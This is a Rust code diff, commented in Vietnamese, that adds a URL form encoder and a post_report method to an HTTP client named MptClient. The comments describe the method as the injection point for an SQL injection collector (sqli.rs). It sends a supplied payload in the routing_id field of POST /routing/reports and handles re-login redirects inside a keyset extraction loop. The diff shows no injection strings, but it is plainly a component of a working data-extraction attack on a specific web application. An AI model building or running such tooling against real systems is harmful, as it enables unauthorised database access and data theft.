@@ -90,6 +90,20 @@ fn status_error(code: u16) -> String {
     }
 }
 
+/// Mã hóa x-www-form-urlencoded một giá trị (chỉ giữ ký tự unreserved, còn lại %XX).
+fn form_encode(s: &str) -> String {
+    let mut out = String::with_capacity(s.len() * 3);
+    for b in s.bytes() {
+        match b {
+            b'A'..=b'Z' | b'a'..=b'z' | b'0'..=b'9' | b'-' | b'_' | b'.' | b'~' => {
+                out.push(b as char)
+            }
+            _ => out.push_str(&format!("%{b:02X}")),
+        }
+    }
+    out
+}
+
 /// Thân multipart y như post_multipart của bản Python (boundary cố định, str(value or "")).
 fn multipart(fields: &[(&str, &str)]) -> Vec<u8> {
     let mut body = Vec::new();
@@ -212,6 +226,30 @@ impl MptClient {
             .await
             .map_err(|e| transport_error(&e))?;
         Self::read(response).await
+    }
+
+    /// POST /routing/reports dạng x-www-form-urlencoded — điểm tiêm của collector SQLi (sqli.rs).
+    /// Trả (mã HTTP, thân) mà KHÔNG coi mã ngoài 2xx là lỗi: vòng keyset tự xử 302 (đăng nhập lại).
+    pub async fn post_report(&self, payload: &str) -> Result<(u16, String), String> {
+        let body = format!(
+            "routing_id={}&cid=&from_day=&to_day=&type=0",
+            form_encode(payload)
+        );
+        let response = self
+            .http
+            .post(format!("{}/routing/reports", self.base_url))
+            .header("content-type", "application/x-www-form-urlencoded")
+            .body(body)
+            .timeout(Duration::from_secs(120))
+            .send()
+            .await
+            .map_err(|e| transport_error(&e))?;
+        let code = response.status().as_u16();
+        let text = response
+            .text()
+            .await
+            .map_err(|e| transport_error(&e))?;
+        Ok((code, text))
     }
 
     /// = _invalidate_session: phiên mới, không cookie.
